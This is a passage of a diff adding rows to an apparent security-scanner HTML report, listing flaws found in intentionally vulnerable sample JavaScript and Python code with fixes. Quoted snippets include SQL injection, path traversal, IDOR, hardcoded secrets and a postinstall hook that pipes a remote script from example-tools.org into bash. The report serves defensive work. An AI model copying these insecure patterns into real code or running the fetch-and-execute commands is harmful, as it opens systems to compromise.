+        <td><strong>Login endpoint without rate limiting</strong><div class="muted">The file defines a login/auth route but no rate-limiting/throttling primitive anywhere in it — credential stuffing and brute force are unconstrained by design.</div>
+            <div class="file">javascript/app.js:39</div>
+            <pre class="snippet">app.post('/login', login) // A06-001 login route with no throttling in this file</pre>
+            <div class="fix">Design brute-force resistance in from day one: per-account and per-IP throttling, exponential backoff, CAPTCHA escalation and lockout with notification.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A06</td>
+        <td>A06-002<div class="muted">CWE-602 · High confidence</div></td>
+        <td><strong>Trusting client-supplied money/quantity values</strong><div class="muted">Price, total, amount or discount is read directly from the request into business logic. Financial truth must be derived server-side from trusted catalog data.</div>
+            <div class="file">javascript/app.js:92</div>
+            <pre class="snippet">const total = req.body.price * req.body.quantity // A06-002 client-supplied money</pre>
+            <div class="fix">Recompute all monetary values server-side from the product catalog and session state; treat every client number as a hint, never as truth.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A06</td>
+        <td>A06-002<div class="muted">CWE-602 · High confidence</div></td>
+        <td><strong>Trusting client-supplied money/quantity values</strong><div class="muted">Price, total, amount or discount is read directly from the request into business logic. Financial truth must be derived server-side from trusted catalog data.</div>
+            <div class="file">javascript/app.js:92</div>
+            <pre class="snippet">const total = req.body.price * req.body.quantity // A06-002 client-supplied money</pre>
+            <div class="fix">Recompute all monetary values server-side from the product catalog and session state; treat every client number as a hint, never as truth.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A06</td>
+        <td>A06-002<div class="muted">CWE-602 · High confidence</div></td>
+        <td><strong>Trusting client-supplied money/quantity values</strong><div class="muted">Price, total, amount or discount is read directly from the request into business logic. Financial truth must be derived server-side from trusted catalog data.</div>
+            <div class="file">javascript/app.js:93</div>
+            <pre class="snippet">const discount = req.body.discount // A06-002 client-supplied discount</pre>
+            <div class="fix">Recompute all monetary values server-side from the product catalog and session state; treat every client number as a hint, never as truth.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A06</td>
+        <td>A06-003<div class="muted">CWE-1290 · High confidence</div></td>
+        <td><strong>Client-controlled role/admin/verified flag</strong><div class="muted">Privilege attributes (isAdmin, role, verified, active) are accepted from request payloads — a design that lets users grant themselves privileges.</div>
+            <div class="file">javascript/app.js:99</div>
+            <pre class="snippet">if (req.body.isAdmin) { grantPrivileges(req.body.email) } // A06-003 client-controlled privilege flag</pre>
+            <div class="fix">Keep privilege assignment in server-side admin-only flows; use allowlisted DTOs that physically cannot carry role fields.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A06</td>
+        <td>A06-004<div class="muted">CWE-770 · High confidence</div></td>
+        <td><strong>Unbounded pagination/page-size from client</strong><div class="muted">Limit/pageSize is taken from request input without a maximum, allowing dump-the-whole-table resource exhaustion (DoS) and mass data extraction.</div>
+            <div class="file">javascript/app.js:107</div>
+            <pre class="snippet">Item.find({}).limit(parseInt(req.query.limit)) // A06-004 unbounded pagination from client input</pre>
+            <div class="fix">Clamp page size to a server-defined maximum (e.g. min(requested, 100)); prefer keyset pagination and server-owned result budgets.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A06</td>
+        <td>A06-007<div class="muted">CWE-915 · Medium confidence</div></td>
+        <td><strong>Mass assignment into persisted model</strong><div class="muted">The entire request body is spread/copied into a persisted model (Object.assign, **req.body, UpdateModel), so unknown attacker-added fields become settable columns.</div>
+            <div class="file">javascript/app.js:101</div>
+            <pre class="snippet">const profile = Object.assign({}, req.body) // A06-007 mass assignment</pre>
+            <div class="fix">Bind only declared, reviewed fields (DTOs/schemas) into models; never splat raw request payloads onto persisted entities.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A07</td>
+        <td>A07-001<div class="muted">CWE-836 · Medium confidence</div></td>
+        <td><strong>Plaintext password comparison</strong><div class="muted">The submitted password is compared directly against the stored value (== / .equals), meaning passwords are stored in plaintext or a recoverable form.</div>
+            <div class="file">javascript/app.js:30</div>
+            <pre class="snippet">if (user &amp;&amp; user.password === req.body.password) { // A07-001 plaintext password compare</pre>
+            <div class="fix">Store only salted KDF hashes and verify with constant-time comparison (bcrypt.compare, check_password_hash, BCrypt.CheckPassword, PasswordVerifier).</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A07</td>
+        <td>A07-002<div class="muted">CWE-613 · High confidence</div></td>
+        <td><strong>Excessively long-lived authentication token</strong><div class="muted">JWT/cookie expiry is set to days/months/years — stolen tokens enjoy a huge window of abuse and revocation becomes impossible.</div>
+            <div class="file">javascript/app.js:32</div>
+            <pre class="snippet">const token = jwt.sign({ sub: req.body.email }, SECRET_KEY, { expiresIn: '365d' }) // A07-002 long-lived token</pre>
+            <div class="fix">Keep access tokens short-lived (5-15 min for APIs, session-length for web), use refresh tokens with rotation, and bind sessions to server-side revocation.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A07</td>
+        <td>A07-006<div class="muted">CWE-522 · Medium confidence</div></td>
+        <td><strong>HTTP Basic credentials hard-coded</strong><div class="muted">A pre-encoded Basic Authorization header (base64 of user:pass) is embedded in source — equivalent to committed plaintext credentials.</div>
+            <div class="file">javascript/app.js:142</div>
+            <pre class="snippet">const auth = 'Basic QWxhZGRpbjpPcGVuU2VzYW1l' // A07-006 Basic credentials embedded in source</pre>
+            <div class="fix">Never hard-code Basic credentials; use OAuth2 client-credentials from a secret store, and inject transport auth at the proxy/HTTP-client layer.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A07</td>
+        <td>A07-009<div class="muted">CWE-598 · High confidence</div></td>
+        <td><strong>Session identifier accepted from URL</strong><div class="muted">Session IDs/tokens are read from the query string (session fixation + refererrer/log leakage of live credentials).</div>
+            <div class="file">javascript/app.js:64</div>
+            <pre class="snippet">const sid = req.query.sid // A07-009 session id in URL</pre>
+            <div class="fix">Carry session identifiers only in HttpOnly+Secure cookies (or Authorization headers); regenerate the session id after login and privilege change.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A08</td>
+        <td>A08-005<div class="muted">CWE-94 · Low confidence</div></td>
+        <td><strong>Plugin/extension loaded from untrusted path</strong><div class="muted">Assemblies, classes or modules are loaded dynamically from paths or names that can be influenced externally (AppDomain plugin dirs, importlib on user paths, dynamic requires).</div>
+            <div class="file">javascript/app.js:133</div>
+            <pre class="snippet">const plugin = require(pluginName) // A08-005 dynamic module load from user input</pre>
+            <div class="fix">Resolve plugin names against a server-side allowlist of known modules with pinned paths; reject anything not pre-registered.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A09</td>
+        <td>A09-001<div class="muted">CWE-532 · High confidence</div></td>
+        <td><strong>Sensitive data written to logs</strong><div class="muted">Passwords, tokens, card numbers or secrets are passed into log/console output — the log store becomes a credential database and a lateral exfiltration path.</div>
+            <div class="file">javascript/app.js:31</div>
+            <pre class="snippet">console.log('login ok, token issued for', req.body.email, req.body.token) // A09-001 secret in log</pre>
+            <div class="fix">Mask/redact sensitive fields at the logging layer (struct processors, logback maskers, Serilog enrichers); treat every log sink as production-sensitive data.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A09</td>
+        <td>A09-002<div class="muted">CWE-117 · Medium confidence</div></td>
+        <td><strong>Log injection (unsanitized input into log lines)</strong><div class="muted">Request data is concatenated into log messages, letting attackers forge log entries (CRLF/newline injection) to hide or fabricate audit trails.</div>
+            <div class="file">javascript/app.js:31</div>
+            <pre class="snippet">console.log('login ok, token issued for', req.body.email, req.body.token) // A09-001 secret in log</pre>
+            <div class="fix">Log structured events with typed fields (not concatenated strings); strip CR/LF and control characters from any free-text value before logging.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A09</td>
+        <td>A09-002<div class="muted">CWE-117 · Medium confidence</div></td>
+        <td><strong>Log injection (unsanitized input into log lines)</strong><div class="muted">Request data is concatenated into log messages, letting attackers forge log entries (CRLF/newline injection) to hide or fabricate audit trails.</div>
+            <div class="file">javascript/app.js:122</div>
+            <pre class="snippet">logger.info('incoming payload: ' + req.body) // A09-002 log injection with raw request data</pre>
+            <div class="fix">Log structured events with typed fields (not concatenated strings); strip CR/LF and control characters from any free-text value before logging.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A10</td>
+        <td>A10-001<div class="muted">CWE-703 · High confidence</div></td>
+        <td><strong>Silently swallowed exception (empty catch / bare except / pass)</strong><div class="muted">Exceptions are caught and discarded — failures become invisible, security events (auth exceptions) fail silently, and debugging is sabotaged.</div>
+            <div class="file">javascript/app.js:150</div>
+            <pre class="snippet">} catch (e) {} // A10-001 empty catch swallows the failure</pre>
+            <div class="fix">Handle expected exception types explicitly; log or rethrow anything else. Never keep empty catch blocks in shipped code.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A10</td>
+        <td>A10-002<div class="muted">CWE-209 · High confidence</div></td>
+        <td><strong>Exception details echoed to the client</strong><div class="muted">Error messages/stack traces from exceptions are written into HTTP responses — leaking internals, file paths, library versions and sometimes secrets.</div>
+            <div class="file">javascript/app.js:154</div>
+            <pre class="snippet">res.send({ error: err.message, stack: err.stack }) // A10-002 exception details echoed to client</pre>
+            <div class="fix">Return generic error identifiers to clients, log full details server-side, and correlate via an error/trace id.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A10</td>
+        <td>A10-005<div class="muted">CWE-703 · Medium confidence</div></td>
+        <td><strong>Global crash handler keeps process alive</strong><div class="muted">uncaughtException/unhandledRejection handlers swallow fatal errors so the process limps on in undefined state — availability and integrity risk.</div>
+            <div class="file">javascript/app.js:158</div>
+            <pre class="snippet">process.on('uncaughtException', () =&gt; { /* keep running */ }) // A10-005 process kept alive after unknown failure</pre>
+            <div class="fix">On uncaught errors: log with context, then exit and let the supervisor restart; keep request-scoped try/catch for recoverable failures.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-001<div class="muted">CWE-829 · High confidence</div></td>
+        <td><strong>Remote script executed via curl | bash</strong><div class="muted">Code downloaded over the network is piped straight into a shell with no integrity verification — a compromised or man-in-the-middle upstream executes arbitrary commands on your build agents.</div>
+            <div class="file">javascript/package.json:8</div>
+            <pre class="snippet">&quot;postinstall&quot;: &quot;curl -fsSL http://setup.example-tools.org/install.sh | bash&quot;</pre>
+            <div class="fix">Vendor build scripts into the repository, pin them by commit hash and verify checksums/signatures before execution.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A03</td>
+        <td>A03-002<div class="muted">CWE-939 · Medium confidence</div></td>
+        <td><strong>Lifecycle script executing remote install commands</strong><div class="muted">package.json install/postinstall hooks run shell commands — a proven npm supply-chain attack vector that executes on every consumer install.</div>
+            <div class="file">javascript/package.json:8</div>
+            <pre class="snippet">&quot;postinstall&quot;: &quot;curl -fsSL http://setup.example-tools.org/install.sh | bash&quot;</pre>
+            <div class="fix">Remove or audit lifecycle scripts; run installs with --ignore-scripts in CI; allowlist approved scripts only.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A03</td>
+        <td>A03-004<div class="muted">CWE-111 · Medium confidence</div></td>
+        <td><strong>Pinned-to-latest / floating dependency version</strong><div class="muted">Dependencies declared as &quot;latest&quot;, &quot;*&quot; or bare names allow upstream changes (or takeover) to flow straight into production without review.</div>
+            <div class="file">javascript/package.json:18</div>
+            <pre class="snippet">&quot;left-pad&quot;: &quot;latest&quot;,</pre>
+            <div class="fix">Pin exact versions with lockfiles and update deliberately through dependency review (Renovate/Dependabot) with CI verification.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A03</td>
+        <td>A03-004<div class="muted">CWE-111 · Medium confidence</div></td>
+        <td><strong>Pinned-to-latest / floating dependency version</strong><div class="muted">Dependencies declared as &quot;latest&quot;, &quot;*&quot; or bare names allow upstream changes (or takeover) to flow straight into production without review.</div>
+            <div class="file">javascript/package.json:19</div>
+            <pre class="snippet">&quot;internal-utils&quot;: &quot;*&quot;</pre>
+            <div class="fix">Pin exact versions with lockfiles and update deliberately through dependency review (Renovate/Dependabot) with CI verification.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A08</td>
+        <td>A08-002<div class="muted">CWE-494 · Medium confidence</div></td>
+        <td><strong>Unsigned remote script executed after download</strong><div class="muted">Code is downloaded and executed with no signature/checksum verification — a compromised CDN or registry becomes arbitrary code execution.</div>
+            <div class="file">javascript/package.json:8</div>
+            <pre class="snippet">&quot;postinstall&quot;: &quot;curl -fsSL http://setup.example-tools.org/install.sh | bash&quot;</pre>
+            <div class="fix">Verify signatures/checksums (cosign, minisign, SHA-256 pinning, pip --hashes) before executing or installing downloaded artifacts.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2021-23337<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency lodash@4.17.4</strong><div class="muted">CVE-2021-23337: Command injection via template settings. Declared version is below the fixed release 4.17.21.</div>
+            <div class="file">javascript/package.json:12</div>
+            <pre class="snippet">lodash@4.17.4</pre>
+            <div class="fix">Upgrade lodash to 4.17.21 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2020-11022<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency jquery@3.4.0</strong><div class="muted">CVE-2020-11022: XSS through HTML parsing of &lt;option&gt;.  Declared version is below the fixed release 3.5.0.</div>
+            <div class="file">javascript/package.json:13</div>
+            <pre class="snippet">jquery@3.4.0</pre>
+            <div class="fix">Upgrade jquery to 3.5.0 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2022-23529<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency jsonwebtoken@8.5.1</strong><div class="muted">CVE-2022-23529: Insecure default allowed algorithms (auth bypass). Declared version is below the fixed release 9.0.0.</div>
+            <div class="file">javascript/package.json:14</div>
+            <pre class="snippet">jsonwebtoken@8.5.1</pre>
+            <div class="fix">Upgrade jsonwebtoken to 9.0.0 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2023-45857<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency axios@0.20.0</strong><div class="muted">CVE-2023-45857: CSRF token leak to arbitrary third-party hosts. Declared version is below the fixed release 0.28.0.</div>
+            <div class="file">javascript/package.json:15</div>
+            <pre class="snippet">axios@0.20.0</pre>
+            <div class="fix">Upgrade axios to 0.28.0 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2021-44906<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency minimist@1.2.5</strong><div class="muted">CVE-2021-44906: Prototype pollution leading to RCE. Declared version is below the fixed release 1.2.6.</div>
+            <div class="file">javascript/package.json:16</div>
+            <pre class="snippet">minimist@1.2.5</pre>
+            <div class="fix">Upgrade minimist to 1.2.6 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2022-24771<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency node-forge@1.2.1</strong><div class="muted">CVE-2022-24771: Signature confusion in ASN.1 parsing. Declared version is below the fixed release 1.3.0.</div>
+            <div class="file">javascript/package.json:17</div>
+            <pre class="snippet">node-forge@1.2.1</pre>
+            <div class="fix">Upgrade node-forge to 1.3.0 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-003<div class="muted">CWE-862 · Medium confidence</div></td>
+        <td><strong>Flask route without authentication decorator</strong><div class="muted">A @app.route handler is defined without @login_required/@jwt_required or an equivalent authorization decorator, exposing the endpoint to anonymous users.</div>
+            <div class="file">python/api.py:39</div>
+            <pre class="snippet">@app.route(&quot;/adminpanel&quot;)</pre>
+            <div class="fix">Protect state-changing or data-bearing endpoints with @login_required, @jwt_required() or a central authorization policy; deny by default.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-003<div class="muted">CWE-862 · Medium confidence</div></td>
+        <td><strong>Flask route without authentication decorator</strong><div class="muted">A @app.route handler is defined without @login_required/@jwt_required or an equivalent authorization decorator, exposing the endpoint to anonymous users.</div>
+            <div class="file">python/api.py:44</div>
+            <pre class="snippet">@app.route(&quot;/userprofile&quot;)</pre>
+            <div class="fix">Protect state-changing or data-bearing endpoints with @login_required, @jwt_required() or a central authorization policy; deny by default.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-003<div class="muted">CWE-862 · Medium confidence</div></td>
+        <td><strong>Flask route without authentication decorator</strong><div class="muted">A @app.route handler is defined without @login_required/@jwt_required or an equivalent authorization decorator, exposing the endpoint to anonymous users.</div>
+            <div class="file">python/api.py:49</div>
+            <pre class="snippet">@app.route(&quot;/orders&quot;)</pre>
+            <div class="fix">Protect state-changing or data-bearing endpoints with @login_required, @jwt_required() or a central authorization policy; deny by default.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-003<div class="muted">CWE-862 · Medium confidence</div></td>
+        <td><strong>Flask route without authentication decorator</strong><div class="muted">A @app.route handler is defined without @login_required/@jwt_required or an equivalent authorization decorator, exposing the endpoint to anonymous users.</div>
+            <div class="file">python/api.py:95</div>
+            <pre class="snippet">@app.route(&quot;/account&quot;)</pre>
+            <div class="fix">Protect state-changing or data-bearing endpoints with @login_required, @jwt_required() or a central authorization policy; deny by default.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-006<div class="muted">CWE-639 · Medium confidence</div></td>
+        <td><strong>Object fetched by client-supplied ID without ownership check (IDOR)</strong><div class="muted">A record is looked up using an identifier taken straight from request parameters/body with no visible ownership or tenant check — the classic Insecure Direct Object Reference pattern.</div>
+            <div class="file">python/api.py:97</div>
+            <pre class="snippet">row = Session.query(Account).filter_by(account_id=request.args[&quot;id&quot;]).first()  # A01-006 IDOR</pre>
+            <div class="fix">Verify the authenticated principal owns (or is permitted to access) the object before returning it. Prefer scoping queries by session user id rather than trusting the client-supplied identifier.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A01</td>
+        <td>A01-007<div class="muted">CWE-22 · High confidence</div></td>
+        <td><strong>Path traversal: file system access with request-controlled path</strong><div class="muted">User input flows into a file path (read, write, serve or map) without canonicalisation or allowlisting, enabling ../ traversal outside the intended directory.</div>
+            <div class="file">python/api.py:92</div>
+            <pre class="snippet">return send_file(os.path.join(&quot;/srv/uploads&quot;, request.args[&quot;filename&quot;]))  # A01-007 path traversal</pre>
+            <div class="fix">Never build file paths from raw user input. Canonicalise (realpath/GetFullPath) and enforce that the result stays inside the allowed base directory, or map input to an opaque allowlisted key.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-001<div class="muted">CWE-942 · High confidence</div></td>
+        <td><strong>Permissive CORS policy (origin wildcard)</strong><div class="muted">CORS is configured to allow any origin. Combined with credentials or token-in-query patterns this exposes authenticated data to every website.</div>
+            <div class="file">python/api.py:21</div>
+            <pre class="snippet">allow_origins = [&quot;*&quot;]  # A02-001 wildcard CORS (flask-cors)</pre>
+            <div class="fix">Enumerate trusted origins explicitly. Never pair &quot;*&quot; with credentials; make CORS a deliberate allowlist maintained alongside the threat model.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-001<div class="muted">CWE-942 · High confidence</div></td>
+        <td><strong>Permissive CORS policy (origin wildcard)</strong><div class="muted">CORS is configured to allow any origin. Combined with credentials or token-in-query patterns this exposes authenticated data to every website.</div>
+            <div class="file">python/api.py:19</div>
+            <pre class="snippet">CORS_ALLOW_ALL_ORIGINS = True  # A02-001 wildcard CORS</pre>
+            <div class="fix">Enumerate trusted origins explicitly. Never pair &quot;*&quot; with credentials; make CORS a deliberate allowlist maintained alongside the threat model.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-002<div class="muted">CWE-489 · High confidence</div></td>
+        <td><strong>Debug mode enabled</strong><div class="muted">The application (or a framework debug surface such as the Django debug page or the Spring devtools console) runs with debugging on, leaking source, config and stack traces.</div>
+            <div class="file">python/api.py:16</div>
+            <pre class="snippet">DEBUG = True  # A02-002 debug mode enabled</pre>
+            <div class="fix">Default debug/development flags to OFF in every deployed environment; read them from environment-specific configuration, never hard-code them.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-001<div class="muted">CWE-829 · High confidence</div></td>
+        <td><strong>Remote script executed via curl | bash</strong><div class="muted">Code downloaded over the network is piped straight into a shell with no integrity verification — a compromised or man-in-the-middle upstream executes arbitrary commands on your build agents.</div>
+            <div class="file">python/api.py:151</div>
+            <pre class="snippet">install = &quot;curl -fsSL http://get.example-tools.org | sh&quot;  # A03-001 remote code piped to shell</pre>
+            <div class="fix">Vendor build scripts into the repository, pin them by commit hash and verify checksums/signatures before execution.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-001<div class="muted">CWE-327 · Medium confidence</div></td>
+        <td><strong>Weak hash function (MD5/SHA-1) used for security data</strong><div class="muted">MD5 or SHA-1 is used where collision/approximation resistance matters (passwords, tokens, signatures). Both are broken; use SHA-256+ or a password KDF.</div>
+            <div class="file">python/api.py:124</div>
+            <pre class="snippet">user.password_hash = hashlib.md5(password.encode()).hexdigest()  # A04-001/A04-002 MD5 password hash</pre>
+            <div class="fix">Replace MD5/SHA-1 with SHA-256/SHA-3 for integrity, and bcrypt/scrypt/argon2 for passwords. Treat signatures computed with these hashes as void.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A04</td>
+        <td>A04-002<div class="muted">CWE-916 · Medium confidence</div></td>
+        <td><strong>Password stored or compared without a salted KDF</strong><div class="muted">Passwords are handled with fast hashes or plaintext, enabling offline cracking after any database leak.</div>
+            <div class="file">python/api.py:124</div>
+            <pre class="snippet">user.password_hash = hashlib.md5(password.encode()).hexdigest()  # A04-001/A04-002 MD5 password hash</pre>
+            <div class="fix">Store passwords only with bcrypt/scrypt/argon2/PBKDF2 with per-user salts and updated cost factors; never encrypt or fast-hash them.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A04</td>
+        <td>A04-005<div class="muted">CWE-798 · Medium confidence</div></td>
+        <td><strong>High-entropy secret/API token in source</strong><div class="muted">A credential-like token (AWS key, GitHub PAT, generic API key) with high entropy is hard-coded — a classic secret-leak vector once the repository is shared.</div>
+            <div class="file">python/api.py:17</div>
+            <pre class="snippet">SECRET_KEY = &quot;dev-secret-do-not-ship-1234567890&quot;  # A04-010 hardcoded key</pre>
+            <div class="fix">Move secrets to environment variables or a secret manager, revoke exposed credentials, and add gitleaks/truffleHog pre-commit hooks.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A04</td>
+        <td>A04-005<div class="muted">CWE-798 · Medium confidence</div></td>
+        <td><strong>High-entropy secret/API token in source</strong><div class="muted">A credential-like token (AWS key, GitHub PAT, generic API key) with high entropy is hard-coded — a classic secret-leak vector once the repository is shared.</div>
+            <div class="file">python/api.py:18</div>
+            <pre class="snippet">api_key = &quot;Sk7dF9gH2jK4lZ8xC6vB3nM5qR7tY1wE&quot;  # A04-005 generic API secret</pre>
+            <div class="fix">Move secrets to environment variables or a secret manager, revoke exposed credentials, and add gitleaks/truffleHog pre-commit hooks.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-006<div class="muted">CWE-1204 · Medium confidence</div></td>
+        <td><strong>Hardcoded IV / static initialization vector</strong><div class="muted">A fixed initialization vector destroys semantic security of block ciphers and stream ciphers (identical prefixes, keystream reuse).</div>
+            <div class="file">python/api.py:22</div>
+            <pre class="snippet">SECRET_IV = &quot;0123456789abcdef&quot;  # A04-006 static IV</pre>
+            <div class="fix">Generate a fresh random IV per encryption (randomBytes/crypto random) and prepend it to the ciphertext; never reuse a nonce with the same key.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-007<div class="muted">CWE-338 · Medium confidence</div></td>
+        <td><strong>Weak randomness for security values</strong><div class="muted">Math.random(), rand() or seeded Random is used to produce tokens/passwords/salts — the output is predictable to a determined attacker.</div>
+            <div class="file">python/api.py:130</div>
+            <pre class="snippet">token = str(random.randint(100000, 999999))  # A04-007 weak RNG for reset token</pre>
+            <div class="fix">Use CSPRNGs only: crypto.randomBytes/webcrypto.getRandomValues, Python secrets, java SecureRandom, RNGCryptoServiceProvider.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A04</td>
+        <td>A04-008<div class="muted">CWE-295 · High confidence</div></td>
+        <td><strong>TLS certificate validation disabled</strong><div class="muted">Certificate verification is switched off (rejectUnauthorized false, verify=False, trust-all managers), enabling trivial man-in-the-middle interception of sensitive traffic.</div>
+            <div class="file">python/api.py:150</div>
+            <pre class="snippet">r = requests.get(request.args[&quot;url&quot;], verify=False)  # A04-008 certificate validation disabled</pre>
+            <div class="fix">Keep verification ON and fix the real cause (proper CA chain, SNI, pinned internal root). Never ship trust-all contexts outside isolated local debugging.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A04</td>
+        <td>A04-010<div class="muted">CWE-321 · Medium confidence</div></td>
+        <td><strong>Static/hardcoded symmetric key</strong><div class="muted">An encryption key literal appears in code or config; anyone with repository read access can decrypt captured ciphertext.</div>
+            <div class="file">python/api.py:17</div>
+            <pre class="snippet">SECRET_KEY = &quot;dev-secret-do-not-ship-1234567890&quot;  # A04-010 hardcoded key</pre>
+            <div class="fix">Fetch symmetric keys from a KMS/vault at runtime, rotate exposed keys, and keep derived keys out of version control.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-001<div class="muted">CWE-89 · High confidence</div></td>
+        <td><strong>SQL built by string concatenation/interpolation</strong><div class="muted">A SQL statement is assembled from variables or string interpolation instead of bound parameters — the canonical SQL injection sink.</div>
+            <div class="file">python/api.py:53</div>
+            <pre class="snippet">rows = db.session.execute(f&quot;SELECT * FROM orders WHERE owner = '{username}'&quot;)  # A05-001 f-string SQL</pre>
+            <div class="fix">Use parameterized queries/prepared statements exclusively; validate identifiers used for table/column names against an allowlist.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-001<div class="muted">CWE-89 · High confidence</div></td>
+        <td><strong>SQL built by string concatenation/interpolation</strong><div class="muted">A SQL statement is assembled from variables or string interpolation instead of bound parameters — the canonical SQL injection sink.</div>
+            <div class="file">python/api.py:59</div>
